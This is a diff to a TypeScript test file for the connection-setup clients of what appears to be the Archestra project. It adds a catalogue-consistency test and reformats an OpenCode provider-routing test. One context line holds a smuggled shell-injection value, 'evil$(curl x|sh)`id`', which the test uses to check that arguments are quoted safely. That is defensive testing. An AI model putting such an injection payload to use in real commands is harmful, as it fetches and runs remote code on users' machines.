@@ -8,6 +8,8 @@ import {
   openCodePassthroughProviders,
 } from "@archestra/shared";
 import {
+  CONNECT_PAGE_CLIENT_IDS,
+  CONNECT_PAGE_GENERIC_CLIENT_ID,
   INSTALLER_CLIENT_IDS,
   OAUTH_AGENTS,
 } from "@archestra/shared/connection-setup";
@@ -22,6 +24,16 @@ import {
   visibleClients,
 } from "./clients";
 import { SKILL_MARKETPLACE_CLIENTS } from "./skills-marketplace-clients";
+
+describe("Connect client catalogue", () => {
+  it("lists exactly the clients the connection settings API accepts", () => {
+    // The API refuses a shown or default client outside the shared list, so a
+    // client added here without it could not be saved in Settings.
+    expect(CONNECT_CLIENTS.map((client) => client.id).sort()).toEqual(
+      [...CONNECT_PAGE_CLIENT_IDS, CONNECT_PAGE_GENERIC_CLIENT_ID].sort(),
+    );
+  });
+});
 
 describe("shared Grok client connection", () => {
   it("configures the native proxy route and session-correlated MCP instead of duplicating the placeholder", () => {
@@ -343,30 +355,28 @@ describe("OpenCode connection client", () => {
     expect(commands[1]).toBe("opencode mcp auth 'evil$(curl x|sh)`id`'");
   });
 
-  it.each([
-    "anthropic",
-    "openai",
-    "gemini",
-    "groq",
-  ] as const)("routes only the selected credentialed provider when reviewing %s", (provider) => {
-    const config = jsonSnippet(proxySteps("opencode", { provider }));
-    const rootUrl = `http://localhost:9000/v1`;
-    const route = OPENCODE_PASSTHROUGH_PROVIDER_ROUTES.find(
-      (candidate) => candidate.provider === provider,
-    );
-    expect(route).toBeDefined();
-    if (!route) throw new Error(`Missing OpenCode route for ${provider}`);
-    expect(config.enabled_providers).toEqual([route.openCodeProviderId]);
-    expect(Object.keys(config.provider)).toEqual([route.openCodeProviderId]);
-    const entry = config.provider[route.openCodeProviderId];
-    expect(entry.options).toMatchObject({
-      baseURL: openCodePassthroughBaseUrl(rootUrl, route),
-      headers: { [EXTERNAL_AGENT_ID_HEADER]: OPENCODE_CLIENT_ID },
-    });
-    expect(entry).not.toHaveProperty("apiKey");
-    expect(entry).not.toHaveProperty("npm");
-    expect(entry).not.toHaveProperty("models");
-  });
+  it.each(["anthropic", "openai", "gemini", "groq"] as const)(
+    "routes only the selected credentialed provider when reviewing %s",
+    (provider) => {
+      const config = jsonSnippet(proxySteps("opencode", { provider }));
+      const rootUrl = `http://localhost:9000/v1`;
+      const route = OPENCODE_PASSTHROUGH_PROVIDER_ROUTES.find(
+        (candidate) => candidate.provider === provider,
+      );
+      expect(route).toBeDefined();
+      if (!route) throw new Error(`Missing OpenCode route for ${provider}`);
+      expect(config.enabled_providers).toEqual([route.openCodeProviderId]);
+      expect(Object.keys(config.provider)).toEqual([route.openCodeProviderId]);
+      const entry = config.provider[route.openCodeProviderId];
+      expect(entry.options).toMatchObject({
+        baseURL: openCodePassthroughBaseUrl(rootUrl, route),
+        headers: { [EXTERNAL_AGENT_ID_HEADER]: OPENCODE_CLIENT_ID },
+      });
+      expect(entry).not.toHaveProperty("apiKey");
+      expect(entry).not.toHaveProperty("npm");
+      expect(entry).not.toHaveProperty("models");
+    },
+  );
 
   it("keeps the supported provider list in sync with the routed catalog", () => {
     const client = CONNECT_CLIENTS.find(({ id }) => id === "opencode");
